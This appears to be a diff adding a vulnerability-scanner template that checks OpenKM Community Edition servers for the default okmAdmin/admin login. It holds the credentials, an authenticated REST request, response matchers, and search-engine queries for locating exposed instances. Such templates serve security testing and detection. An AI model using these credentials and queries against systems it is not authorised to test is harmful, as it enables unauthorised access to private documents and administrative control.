@@ -1,0 +1,48 @@
+id: openkm-default-login
+
+info:
+  name: OpenKM - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    OpenKM Community Edition contains a default login caused by the initial database script creating the okmAdmin account with ROLE_ADMIN and the password admin without forcing a change, letting remote attackers read, change or delete every document and manage users and configuration.
+  reference:
+    - https://hub.docker.com/r/openkm/openkm-ce
+    - https://docs.openkm.com/kcenter/view/okm-6.3-com/using-docker.html
+    - https://github.com/openkm/document-management-system/blob/v6.3.12/src/main/resources/default.sql
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+    cpe: cpe:2.3:a:openkm:openkm:*:*:*:*:*:*:*:*
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: openkm
+    product: openkm
+    shodan-query: http.title:"OpenKM"
+    fofa-query: title="OpenKM" || body="OpenKM"
+  tags: openkm,default-login
+
+variables:
+  username: "okmAdmin"
+  password: "admin"
+
+http:
+  - raw:
+      - |
+        GET /OpenKM/services/rest/repository/getRootFolder HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Basic {{base64(username + ':' + password)}}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains_all(body, "<folder>", "<path>/okm:root</path>", "<permissions>")'
+          - 'contains(content_type, "xml")'
+          - 'status_code == 200'
+        condition: and
+# digest: 4b0a00483046022100e9a54b4b13b051392ef4f970e791a641f92336efe79fbc1f87fc0cbbd1e8a95f022100a216f5370e2681440c6d257e4c31ab449ca2bdf65d62bd7b8b2a2f7845ab31e8:922c64590222798bb761d5b6d8e72950
